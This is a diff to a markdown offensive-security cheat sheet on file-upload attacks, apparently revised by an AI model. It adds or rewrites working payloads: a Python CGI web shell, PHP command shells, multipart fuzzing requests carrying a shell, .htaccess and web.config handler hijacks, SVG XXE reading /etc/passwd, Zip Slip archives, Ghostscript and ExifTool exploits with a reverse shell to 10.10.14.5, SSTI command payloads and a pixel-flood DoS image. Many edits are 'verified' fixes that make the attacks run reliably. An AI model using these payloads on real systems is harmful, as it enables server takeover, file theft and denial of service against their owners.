@@ -114,13 +114,13 @@ def shell():
 ```
 
 ```python
-# CGI — save as shell.py in cgi-bin/
 #!/usr/bin/env python3
-import cgi, subprocess
-print("Content-Type: text/html\n")
-form = cgi.FieldStorage()
-cmd = form.getvalue('cmd','id')
-print(subprocess.check_output(cmd,shell=True).decode())
+# CGI — save as shell.py in cgi-bin/ (chmod +x). The stdlib `cgi` module was REMOVED in
+# Python 3.13, so parse QUERY_STRING directly — this works on every Python 3:
+import os, subprocess, urllib.parse
+q = urllib.parse.parse_qs(os.environ.get("QUERY_STRING", ""))
+print("Content-Type: text/plain\n")
+print(subprocess.run(q.get("cmd", ["id"])[0], shell=True, capture_output=True, text=True).stdout)
 ```
 
 ---
@@ -173,12 +173,12 @@ Server blocks specific extensions (`.php`, `.asp`, etc.) — try alternatives.
 ### PHP alternatives
 
 ```bash
-.php .php2 .php3 .php4 .php5 .php6 .php7 .php8
-.pht .phar .phtm .phtml .pgif .shtml
-.inc .pif .wbmp
+.php .phtml .phar                         # execute on Debian/Ubuntu/Kali defaults
+.php2 .php3 .php4 .php5 .php6 .php7 .php8 .pht .phtm .pgif .inc   # only if the server maps them (older/custom configs)
+.shtml                                    # not PHP — Server-Side Includes, needs mod_include: <!--#exec cmd="id" -->
 ```
 
-> [!warning] `.phps` is NOT an RCE bypass — on default configs it maps to the PHP **source-display** handler (shows highlighted source, doesn't execute). Drop it from exec attempts (keep it only for source disclosure). Which of the above actually execute depends on the server's `handler`/`AddType` config — confirm per target.
+> [!warning] **Most of the alternates don't execute on a modern Debian-family Apache.** Its PHP handler is `<FilesMatch "\.ph(?:ar|p|tml)$">`. Tested against Apache + mod_php 8.4 with Kali's stock `php8.4.conf`: only `.php`, `.phtml` and `.phar` ran. `.php5`, `.php7`, `.pht` and `.phtm` came back as **plain source with a 200**. If the response is your own PHP source, the upload worked and the extension didn't. `.phps` is mapped to the source handler and then `Require all denied`, so it's a **403**, not even source disclosure, on these configs. Older/CentOS/cPanel/custom `AddHandler` configs are where the long tail pays off.
 
 ### ASP alternatives
 
@@ -188,7 +188,7 @@ Server blocks specific extensions (`.php`, `.asp`, etc.) — try alternatives.
 
 ### Case Sensitivity Bypass
 
-Filters doing string comparison without `.toLowerCase()` miss mixed-case variants:
+Filters doing string comparison without `.toLowerCase()` miss mixed-case variants. **But the server must also *execute* the mixed-case name.** Debian's handler regex is case-sensitive, so `shell.PHP` passes a sloppy filter and is then served as **source** (verified). Case tricks pay off on **IIS/Windows** (case-insensitive) and on Apache configs that map PHP via `AddType`/`AddHandler`, where mod_mime extension matching is case-insensitive:
 
 ```bash
 shell.PHP   shell.Php   shell.pHp   shell.PhP
@@ -208,13 +208,30 @@ perms = [''.join(c) for c in product(*[(ch.lower(), ch.upper()) for ch in ext])]
 
 ### Fuzz extensions with ffuf
 
-```bash
-# Download extension wordlist
-wget https://raw.githubusercontent.com/danielmiessler/SecLists/master/Discovery/Web-Content/web-extensions.txt
+ffuf has **no multipart `-F` flag**; it fuzzes a **raw request file** instead (`-request`). Capture the upload in Burp, use *Copy to file* (it keeps the CRLFs multipart needs), and put `FUZZ` where the extension goes:
 
-# Upload a file with each extension and look for non-blocked responses
-ffuf -u http://target.com/upload.php -X POST -F "file=@shell.FUZZ;type=image/jpeg" -F "submit=Upload" -w web-extensions.txt -mc 200 -fs <blocked_response_size>
+```text
+# req.txt
+POST /upload.php HTTP/1.1
+Host: target.com
+Content-Type: multipart/form-data; boundary=----X
+
+------X
+Content-Disposition: form-data; name="file"; filename="shellFUZZ"
+Content-Type: image/jpeg
+
+<?php system($_GET['cmd']); ?>
+------X--
 ```
+
+```bash
+# SecLists web-extensions.txt entries already start with "." -> filename="shellFUZZ"
+ffuf -request req.txt -request-proto http \
+  -w /usr/share/seclists/Discovery/Web-Content/web-extensions.txt:FUZZ \
+  -fr 'not allowed|invalid'          # drop the rejection message (or -mr on the success string)
+```
+
+> [!note] Verified on ffuf 2.1.0 against a local upload page that blocks `php/phtml/phar`: `-fr 'not allowed'` returned exactly the accepted extensions (`jpg`, `png`, `php5`). Upload-accepted ≠ executes; follow each hit with a request to the stored file.
 
 ### Fuzz with Burp Intruder
 
@@ -235,25 +252,22 @@ Server only allows specific extensions — trick it into accepting executable fi
 ### Double Extension
 
 ```text
-shell.jpg.php     → if server stops at first extension (jpg)
-shell.php.jpg     → if server executes on first extension, ignores last
-shell.php%00.jpg  → null byte — truncates at %00 (older PHP/servers)
+shell.jpg.php     → beats a filter that only checks ".jpg" is PRESENT (unanchored regex / `strpos`);
+                    the name still ENDS in .php, so a normal handler executes it (verified)
+shell.php.jpg     → executes only when Apache maps PHP with `AddHandler ... .php` — mod_mime
+                    then honours EVERY extension in the name, so ".php" anywhere counts (verified).
+                    Under the Debian FilesMatch default it is just served as source.
+shell.php%00.jpg  → null byte truncates at %00 (PHP < 5.3.4)
 ```
 
 ### Filename Length Truncation
 
-Some backends truncate filenames at a fixed length (e.g., 255 bytes). If the filter validates the full string but the OS stores only the first N chars, pad with junk to push the allowed extension out of range:
+This works only when the **application** shortens the name *after* validating it, e.g. `substr($name, 0, 100)`, a `VARCHAR(100)` column the stored path is rebuilt from, or a framework "max length" sanitiser. **The OS does not silently truncate.** On Linux a name over 255 bytes fails outright with `ENAMETOOLONG` (verified), and a name of exactly 255 bytes is stored as-is with its `.jpg` intact. So first find the app's limit (upload names of increasing length and watch where the stored name gets cut), then make `.php` end exactly at that limit:
 
 ```bash
-# If max filename ~255 bytes, the .jpg gets truncated, leaving .php
-shell.php[AAA...255 chars total].jpg
-```
-
-```bash
-# Generate a padded filename (255-char limit example)
-python3 -c "print('shell.php' + 'A'*242 + '.jpg')"
-# 'shell.php'(9) + 242 A's + '.jpg'(4) = 255 chars → OS truncates the '.jpg' off the end
-# Server validates "...AAAA.jpg", truncates on disk to "shell.phpAAAA..." → executes as PHP
+# App truncates to N chars: put ".php" so it ENDS at position N, then the allowed ext beyond it
+N=100; python3 -c "n=$N; b='shell'; print(b + 'A'*(n-len(b)-4) + '.php' + '.jpg')"
+# validated as "...AAA.php.jpg" (ends .jpg) -> truncated to the first 100 chars -> "...AAA.php"
 ```
 
 ### Character Injection
@@ -280,7 +294,8 @@ done
 Fuzz with generated list:
 
 ```bash
-ffuf -u http://target.com/upload.php -X POST -F "file=@shell.FUZZ;type=image/jpeg" -w upload_wordlist.txt -mc 200 -fs <blocked_size>
+# raw-request method (ffuf has no -F) — these entries are WHOLE names, so the template is filename="FUZZ"
+ffuf -request req.txt -request-proto http -w upload_wordlist.txt:FUZZ -fr 'not allowed|invalid'
 ```
 
 ### Windows Filename Quirks (IIS / .NET)
@@ -301,11 +316,17 @@ shell.asp;.jpg      → legacy IIS 6 semicolon parse bug → executes as shell.a
 If `.htaccess` can be uploaded, force Apache to execute a custom extension as PHP:
 
 ```apache
-# Upload this as .htaccess
+# Upload this as .htaccess — mod_php
 AddType application/x-httpd-php .jpg
+
+# PHP-FPM stacks ignore that MIME type; hand the extension to the FPM socket instead
+# (socket path from the target's /etc/apache2/conf-enabled/php*-fpm.conf, read via LFI if you can):
+<FilesMatch "\.jpg$">
+  SetHandler "proxy:unix:/run/php/php8.2-fpm.sock|fcgi://localhost"
+</FilesMatch>
 ```
 
-Then upload `shell.jpg` containing PHP code — Apache executes it.
+Then upload `shell.jpg` containing PHP code. Apache executes it **only if `AllowOverride` permits `FileInfo`** in that directory. Verified: the identical `.htaccess` executed `shell.jpg` under `AllowOverride FileInfo` and was **ignored** under `AllowOverride None`, which is the Debian default for `/var/www`. A clean "it uploaded but nothing changed" is that directive, not your syntax.
 
 ### web.config Upload (IIS)
 
@@ -328,10 +349,12 @@ Then upload `shell.jpg` containing PHP code — Apache executes it.
    </system.webServer>
 </configuration>
 <%
-Set oScript = Server.CreateObject("WSCRIPT.SHELL")
-Execute(oScript.exec(Request("cmd")).StdOut.Readall())
+Set oScript = Server.CreateObject("WScript.Shell")
+Response.Write(oScript.Exec("cmd.exe /c " & Request("cmd")).StdOut.ReadAll())
 %>
 ```
+
+> [!note] `Execute(...)` (as this payload was often copied) would run the command's *output* as VBScript; `Response.Write` is what returns it. The handler routes `.config` to **classic ASP** (`asp.dll`), which is an optional IIS role feature, not installed by default. No ASP feature, no execution.
 
 ---
 
@@ -358,7 +381,10 @@ wget https://raw.githubusercontent.com/danielmiessler/SecLists/master/Discovery/
 grep 'image/' web-all-content-types.txt > image-content-types.txt
 
 # Fuzz
-ffuf -u http://target.com/upload.php -X POST -F "file=@shell.php;type=FUZZ" -w image-content-types.txt -mc 200 -fs <blocked_size>
+# same raw-request method as the extension fuzz — FUZZ goes in the PART's Content-Type line:
+#   Content-Disposition: form-data; name="file"; filename="shell.php"
+#   Content-Type: FUZZ
+ffuf -request req.txt -request-proto http -w image-content-types.txt:FUZZ -fr 'not allowed|invalid'
 ```
 
 ---
@@ -477,6 +503,8 @@ When you can upload files but they won't be executed — attack what processes/r
 
 ### SVG — XXE (read local file)
 
+> [!note] Only fires if the **server parses** the SVG with external entities enabled: a PHP `simplexml`/`DOMDocument` call with `LIBXML_NOENT`, an old Java/.NET parser, or an image pipeline that rasterises SVG. Modern libxml2 does not load external entities by default. Browser rendering is the XSS case above, not XXE.
+
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE svg [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
@@ -502,7 +530,7 @@ echo "<base64_output>" | base64 -d
 exiftool -Comment=' "><img src=1 onerror=alert(window.origin)>' HTB.jpg
 ```
 
-Then change `Content-Type` to `text/html` in the serve response (or via another vuln) to trigger execution.
+It fires wherever the app later **renders that metadata into HTML** without encoding, such as an image-details page or an admin gallery showing EXIF fields. The image file itself, served as `image/jpeg`, never executes it.
 
 ### Filename — Stored XSS
 
@@ -575,7 +603,7 @@ When direct execution is blocked but LFI exists — upload to a readable path, i
 
 ```bash
 # Step 1: upload shell disguised as image
-curl -X POST http://target.com/upload.php -F "file=@shell.php.jpg" -F "Content-Type: image/jpeg"
+curl -X POST http://target.com/upload.php -F "file=@shell.php.jpg;type=image/jpeg"
 
 # Step 2: find the upload path (e.g., /uploads/shell.php.jpg)
 
@@ -593,23 +621,25 @@ curl "http://target.com/page.php?file=../uploads/shell.php.jpg&cmd=id"
 Upload a file that gets validated then deleted — execute it in the window between upload and deletion.
 
 ```python
-# Turbo Intruder — race condition
+# Turbo Intruder — send the upload (the request you right-clicked) and a burst of GETs to the
+# stored file in ONE gated release. Without gate='...' on each queue() call, openGate() has
+# nothing to release and the requests just go out sequentially.
 def queueRequests(target, wordlists):
     engine = RequestEngine(endpoint=target.endpoint,
                            concurrentConnections=1,
-                           requestsPerConnection=100,
-                           pipeline=False)
-
-    # Queue many upload + execute requests simultaneously
-    for i in range(20):
-        engine.queue(target.req)
-
+                           engine=Engine.BURP2)          # HTTP/2 single-packet attack
+    trigger = 'GET /uploads/shell.php?cmd=id HTTP/2\r\nHost: target.com\r\n\r\n'
+    engine.queue(target.req, gate='race1')               # the upload
+    for i in range(10):
+        engine.queue(trigger, gate='race1')              # hits on the not-yet-deleted file
     engine.openGate('race1')
 
 def handleResponse(req, interesting):
-    if req.status == 200 and 'uid=' in req.response:
+    if 'uid=' in req.response:
         table.add(req)
 ```
+
+> [!tip] No Turbo Intruder? Burp Repeater does the same: put the upload and several copies of the GET in one **tab group** and choose **Send group in parallel (single-packet attack)**.
 
 Workflow:
 ```text
@@ -645,10 +675,10 @@ If the application extracts zip/tar archives, filenames inside the archive can c
 
 ```bash
 # Create a malicious zip with path traversal filename
-# Method 1: evilarc (python script — git clone, not pip)
+# Method 1: evilarc (python script — git clone, not pip). It is PYTHON 2 (print statements).
 git clone https://github.com/ptoomey3/evilarc
 # -o = target OS (unix/win), -d = traversal depth, -p = path prefix, -f = output archive
-python3 evilarc/evilarc.py shell.php -o unix -d 6 -p var/www/html/ -f evil.zip
+python2 evilarc/evilarc.py shell.php -o unix -d 6 -p var/www/html/ -f evil.zip
 
 # Method 2: manual with Python
 python3 -c "
@@ -657,9 +687,10 @@ with zipfile.ZipFile('evil.zip','w') as z:
     z.write('shell.php', '../../var/www/html/shell.php')
 "
 
-# Method 3: using zip with --junk-paths bypass
-zip evil.zip shell.php
-# Then rename the entry inside with zipinfo/hexedit
+# Method 3: Info-ZIP keeps a relative ../ path exactly as you give it (verified) —
+# so stand N levels deep and zip the file by its ../ path:
+mkdir -p a/b && cp shell.php . && (cd a/b && zip ../../evil.zip ../../shell.php)
+unzip -l evil.zip            # entry name: ../../shell.php
 ```
 
 Targets to overwrite:
@@ -670,6 +701,8 @@ Targets to overwrite:
 /etc/passwd                   → overwrite with custom root entry
 ```
 
+> [!note] Every target writes **as the extracting process**. `/etc/passwd` and `/etc/cron.d/` need the extractor to run as root, which is a background worker or a root cron job doing the unzip, not the web user. As `www-data`, aim at the web root or the app's own config/code.
+
 ---
 
 ## ImageMagick — ImageTragick (CVE-2016-3714)
@@ -678,7 +711,7 @@ If the server uses ImageMagick to process/resize uploaded images, it may be vuln
 
 ```bash
 # Check if ImageMagick is in use (look for convert/identify calls in errors/headers)
-# Version < 6.9.3-9 is vulnerable
+# Fixed in 6.9.3-10 / 7.0.1-1 — anything earlier is vulnerable
 
 # Method 1: MVG polyglot payload (most common)
 cat > exploit.mvg << 'EOF'
@@ -688,10 +721,13 @@ fill 'url(https://example.com/image.jpg"|id; ")'
 pop graphic-context
 EOF
 
-# Method 2: .jpg disguised as MVG
-# Prepend JPEG magic bytes and save as exploit.jpg — server processes it as image
+# Method 2: the 2016 advisory's trick was simply naming the MVG "exploit.jpg" (vulnerable-era
+# builds content-sniffed it). Do NOT prepend JPEG magic bytes — that makes it parse as a JPEG.
+# Note that on a current build an MVG named .jpg is decoded as JPEG (verified on 7.1.2), so this
+# variant only matters on genuinely old, vulnerable installs anyway.
 
-# Method 3: .svg with ImageMagick delegate
+# Method 3 (separate bug — CVE-2020-29599, IM < 6.9.11-40 / 7.0.10-40): shell injection via the
+# PDF "authenticate" password, reached through an MSL/SVG wrapper. Needs Ghostscript for pdf:
 cat > exploit.svg << 'EOF'
 <image authenticate='ff" `id > /tmp/pwned`;"'>
   <read filename="pdf:/etc/passwd"/>
@@ -722,16 +758,29 @@ If ImageMagick *resizes or converts* an uploaded PNG, a `tEXt` chunk whose keywo
 # Build the malicious PNG
 git clone https://github.com/entr0pie/CVE-2022-44268
 cd CVE-2022-44268
+pip install pypng            # it imports `png` (use a venv on Kali — system pip is blocked)
 python3 CVE-2022-44268.py /etc/passwd
-# produces image.png with the profile chunk pointing at /etc/passwd
+# reads the repo's source.png, writes output.png with the profile chunk pointing at /etc/passwd
 
 # Upload it, let the app resize/convert it, then fetch the processed copy
-curl -s -X POST http://<TARGET>/upload -F "file=@image.png"
+curl -s -X POST http://<TARGET>/upload -F "file=@output.png"
 curl -s http://<TARGET>/uploads/processed_image.png -o out.png
 
-# Extract the embedded profile and decode it (it comes back as hex)
-identify -verbose out.png | grep -A99999 "Raw profile type" | tail -n +2 \
-  | tr -d '\n ' | xxd -r -p
+# Extract the embedded profile. Don't grep `identify -verbose`: current ImageMagick (7.1.2)
+# prints only "Profile-txt: N bytes", not the hex. Read the PNG text chunk directly instead:
+cat > rawprofile.py <<'EOF'
+import sys, struct, zlib
+d = open(sys.argv[1], 'rb').read(); p = 8
+while p < len(d):
+    n, t = struct.unpack('>I4s', d[p:p+8]); body = d[p+8:p+8+n]; p += 12 + n
+    if t in (b'tEXt', b'zTXt'):
+        key, _, val = body.partition(b'\x00')
+        if t == b'zTXt': val = zlib.decompress(val[1:])
+        if key.startswith(b'Raw profile type'):          # body = "", name, length, hex lines...
+            sys.stdout.buffer.write(bytes.fromhex(''.join(val.decode().split('\n')[3:])))
+EOF
+python3 rawprofile.py out.png
+# verified on a test PNG before AND after an ImageMagick 7.1.2 re-encode (the server-side step)
 ```
 
 > [!tip] The file only comes back if the server returns the *processed* image to you. If the app resizes on upload but never serves the result, this is a dead end — confirm you can retrieve the output before spending time on it.
@@ -744,11 +793,11 @@ ImageMagick **delegates PostScript/EPS/PDF handling to Ghostscript by default**,
 # Generate a malicious EPS
 git clone https://github.com/jakabakos/CVE-2023-36664-Ghostscript-command-injection
 cd CVE-2023-36664-Ghostscript-command-injection
-python3 CVE_2023_36664_exploit.py --generate --payload "curl http://10.10.14.5:8000/pwned" --filename exploit.eps
+# --generate REQUIRES -x ps|eps; the script appends the extension itself (-f exploit -> exploit.eps)
+python3 CVE_2023_36664_exploit.py --generate -x eps -f exploit --payload "curl http://10.10.14.5:8001/pwned"
 
-# Reverse shell variant
-python3 CVE_2023_36664_exploit.py --generate \
-  --payload "bash -c 'bash -i >& /dev/tcp/10.10.14.5/4444 0>&1'" --filename exploit.eps
+# Built-in reverse shell mode (-r with -ip/-port; can't be combined with --payload)
+python3 CVE_2023_36664_exploit.py --generate -x eps -f exploit -r -ip 10.10.14.5 -port 9001
 
 # Upload — it fires when the server converts/thumbnails the file
 curl -s -X POST http://<TARGET>/upload -F "file=@exploit.eps"
@@ -756,7 +805,9 @@ curl -s -X POST http://<TARGET>/upload -F "file=@exploit.eps"
 
 > [!tip] Rename to `.jpg`/`.png` if the upload filter only checks the extension — ImageMagick sniffs content, so it will still route the file to the Ghostscript delegate. This is why an "images only" whitelist does not close this off.
 
-> [!warning] Patched in Ghostscript 10.01.2 (July 2023). Version-check first via an error message or `identify -version` output if you can reach it — blind attempts are noisy and write to the target's logs.
+> [!warning] Affects Ghostscript **through 10.01.2**; fixed in **10.02.0**. Version-check first via an error message or `identify -version` output if you can reach it, because blind attempts are noisy and land in the target's logs.
+
+> [!note] **ImageMagick's `policy.xml` decides whether Ghostscript is reachable at all.** Debian/Ubuntu's ImageMagick-6 packages have long shipped `rights="none"` for the `PS`/`EPS`/`PDF`/`XPS` coders, which kills this path. Kali's ImageMagick 7.1.2 policy blocks only `HTTP`/`HTTPS` and `@`-file reads and leaves PS/EPS/PDF enabled (verified). If you can read the target's `/etc/ImageMagick-*/policy.xml` through another bug, check before firing.
 
 ### ExifTool RCE via Metadata Parsing (CVE-2021-22204)
 
@@ -765,8 +816,9 @@ Many apps run **exiftool** on uploads to *strip* metadata — so the tool meant 
 ```bash
 git clone https://github.com/convisolabs/CVE-2021-22204-exiftool
 cd CVE-2021-22204-exiftool
-# edit the reverse-shell payload (IP/port) in exploit.py, then:
-python3 exploit.py                    # produces image.jpg
+sudo apt install djvulibre-bin        # the script shells out to bzz + djvumake (and exiftool)
+# set ip = / port = at the top of exploit.py (defaults 127.0.0.1 / 9090), then:
+python3 exploit.py                    # rewrites the repo's image.jpg IN PLACE with the payload
 # Upload image.jpg — fires the moment the server runs exiftool on it
 ```
 
@@ -779,10 +831,17 @@ python3 exploit.py                    # produces image.jpg
 ## DoS via File Upload
 
 ```bash
-# Pixel flooding — compressed image with huge dimensions
-# Creates a small file that decompresses to massive memory usage
-# -size wants WxH (ImageMagick rejects 0xffff0000). 65500x65500 ≈ 12 GB decompressed:
-convert -size 65500x65500 xc:white bomb.png
+# Pixel flooding — a tiny PNG whose header CLAIMS huge dimensions. Don't render a real
+# 65500x65500 image locally (that's the ~12 GB on YOUR box); patch the IHDR of a 1x1 PNG:
+convert -size 1x1 xc:white small.png
+python3 -c "
+import struct,zlib; d=bytearray(open('small.png','rb').read())
+d[16:24]=struct.pack('>II',65500,65500)                          # width, height
+d[29:33]=struct.pack('>I',zlib.crc32(bytes(d[12:29]))&0xffffffff) # fix the IHDR CRC
+open('flood.png','wb').write(d)"
+file flood.png     # 294 bytes -> 'PNG image data, 65500 x 65500' (verified)
+# ImageMagick with sane policy limits refuses it ('width exceeds user limit') — that refusal
+# is itself the tell that the target has resource limits; raw GD/PIL pipelines often don't
 
 # Zip bomb — nested archives that expand to huge size
 # 42.zip = 42kb → 42 nested layers → 4.5 petabytes uncompressed
@@ -819,13 +878,15 @@ If the application accepts template files and renders them server-side (Jinja2, 
 
 ```jinja2
 {{''.__class__.__mro__[1].__subclasses__()[401]('id',shell=True,stdout=-1).communicate()[0].decode()}}
+# [401] = subprocess.Popen on ONE specific build — the index differs per Python/app; list
+# {{''.__class__.__mro__[1].__subclasses__()}} first and find Popen's position
 ```
 
 ### Twig RCE payload
 
 ```twig
 {{['id']|filter('system')}}
-{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}   {# Twig 1.x only #}
 ```
 
 ### Freemarker RCE payload
@@ -905,17 +966,18 @@ url=http://<collaborator-url>/test
 [ ] Upload minimal PHP shell directly — check if it executes
 [ ] Client-side bypass: remove JS validation, intercept with Burp
 [ ] Fuzz extensions with web-extensions.txt (blacklist bypass)
-[ ] Try case sensitivity: shell.PHP, shell.Php, shell.pHp
-[ ] Try double extension: shell.jpg.php, shell.php.jpg
+[ ] Try case sensitivity: shell.PHP, shell.Php (pays off on IIS / AddHandler configs — Debian Apache serves it as source)
+[ ] Try double extension: shell.jpg.php (unanchored filter), shell.php.jpg (AddHandler configs only)
+[ ] A 200 that returns YOUR PHP SOURCE = uploaded but the extension isn't executed — change extension, not payload
 [ ] Windows target? → trailing dot/space (shell.aspx. / shell.aspx␠), ADS (shell.aspx::$DATA), IIS6 semicolon (shell.asp;.jpg)
 [ ] Try null byte: shell.php%00.jpg
-[ ] Try filename length truncation: shell.php + 242xA + .jpg (= 255 total)
+[ ] App truncates long names? find its limit, then end ".php" exactly at it (the OS never truncates — >255 = error)
 [ ] Generate char injection wordlist and fuzz
 [ ] Change Content-Type to image/jpeg — fuzz full list
 [ ] Add magic bytes — GIF89a (reliable; passes file + getimagesize); confirm with `file` before upload
 [ ] Inject PHP into real image via exiftool (polyglot)
 [ ] Traversal in the multipart filename itself (../../shell.php) — escape upload dir / overwrite
-[ ] Try .htaccess upload (Apache) / web.config (IIS)
+[ ] Try .htaccess upload (Apache — needs AllowOverride FileInfo) / web.config (IIS — needs classic ASP for the .config trick)
 [ ] Discover upload path if not disclosed
 [ ] Try LFI+upload chain if LFI exists
 [ ] SVG/XXE if image uploads accepted
@@ -936,25 +998,25 @@ url=http://<collaborator-url>/test
 | Goal | Payload / Command |
 |---|---|
 | Minimal PHP shell | `<?php system($_GET['cmd']); ?>` |
-| Blacklist bypass — alt extensions | `.pht .phar .phtm .phtml` (confirm handler config; `.phps` is source-display, not exec) |
-| Double extension | `shell.php.jpg` (executes on first ext) or `shell.jpg.php` |
+| Blacklist bypass — alt extensions | `.phtml .phar` execute on Debian defaults; `.php5/.pht/.phtm` only on configs that map them (`.phps` = 403 on Debian) |
+| Double extension | `shell.jpg.php` (unanchored filter) · `shell.php.jpg` (only with `AddHandler`) |
 | Null byte truncation (legacy) | `shell.php%00.jpg` |
 | Windows trailing-dot / ADS | `shell.aspx.` or `shell.aspx::$DATA` → stored as `shell.aspx` |
-| Fuzz extensions | `ffuf -u http://target.com/upload.php -X POST -F "file=@shell.FUZZ;type=image/jpeg" -w web-extensions.txt -mc 200` |
+| Fuzz extensions | Burp *Copy to file* → `filename="shellFUZZ"` → `ffuf -request req.txt -request-proto http -w web-extensions.txt:FUZZ -fr 'not allowed'` (ffuf has no `-F`) |
 | Content-Type bypass | Change `Content-Type: application/x-php` → `image/jpeg` in Burp |
 | MIME/magic-byte bypass (reliable) | `printf 'GIF89a\n' > shell.php; echo '<?php system($_GET["cmd"]); ?>' >> shell.php` (JPEG needs `\xff\xd8\xff\xe0`, not 3 bytes) |
 | Hex-edit header in place (length-preserving) | Burp **Hex** tab on the upload, or `xxd f > f.hex` → edit offset 0 → `xxd -r f.hex > f` |
 | EXIF-embedded payload | `exiftool -Comment='<?php system($_GET["cmd"]); ?>' image.jpg -o shell.jpg` |
-| .htaccess upload (Apache) | Upload `.htaccess` with `AddType application/x-httpd-php .jpg` |
+| .htaccess upload (Apache) | `AddType application/x-httpd-php .jpg` — works only under `AllowOverride FileInfo` (Debian default `None`) |
 | Polyglot JPG+PHP | `cat real.jpg shell.php > polyglot.php` |
 | Discover upload path | `ffuf -u http://target.com/FUZZ/shell.php -w raft-medium-directories.txt -mc 200` |
 | LFI + upload chain | Upload `shell.php.jpg` → `?file=../uploads/shell.php.jpg&cmd=id` |
 | SVG XXE | `<!DOCTYPE svg [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>` |
 | Stored XSS via filename | `"><img src=x onerror=alert(window.origin)>.jpg` |
 | Filename path traversal (direct) | `filename="../../../var/www/html/shell.php"` in the multipart part |
-| Zip Slip path traversal | `python3 evilarc/evilarc.py shell.php -o unix -d 6 -p var/www/html/ -f evil.zip` |
-| ImageMagick PNG file read (CVE-2022-44268) | `python3 CVE-2022-44268.py /etc/passwd` → upload → `identify -verbose out.png` → `xxd -r -p` |
-| Ghostscript RCE via ImageMagick (CVE-2023-36664) | `python3 CVE_2023_36664_exploit.py --generate --payload "<cmd>" --filename exploit.eps` |
+| Zip Slip path traversal | `python2 evilarc/evilarc.py shell.php -o unix -d 6 -p var/www/html/ -f evil.zip` |
+| ImageMagick PNG file read (CVE-2022-44268) | `python3 CVE-2022-44268.py /etc/passwd` → upload `output.png` → fetch result → `python3 rawprofile.py out.png` |
+| Ghostscript RCE via ImageMagick (CVE-2023-36664) | `python3 CVE_2023_36664_exploit.py --generate -x eps -f exploit --payload "<cmd>"` (GS ≤ 10.01.2) |
 | ExifTool RCE (CVE-2021-22204) | convisolabs PoC → crafted DjVu-in-JPEG → RCE when server runs exiftool (≤12.23) |
 | SSTI probe (post-upload template render) | `{{7*7}}` (Jinja2/Twig) or `${7*7}` (Freemarker/Mako) |
 | Upload-from-URL SSRF | `url=http://169.254.169.254/latest/meta-data/` |
@@ -962,5 +1024,5 @@ url=http://<collaborator-url>/test
 ---
 
 *Created: 2026-03-02*
-*Updated: 2026-09-01*
-*Model: claude-opus-5*
+*Updated: 2026-10-11*
+*Model: claude-opus-5-5*
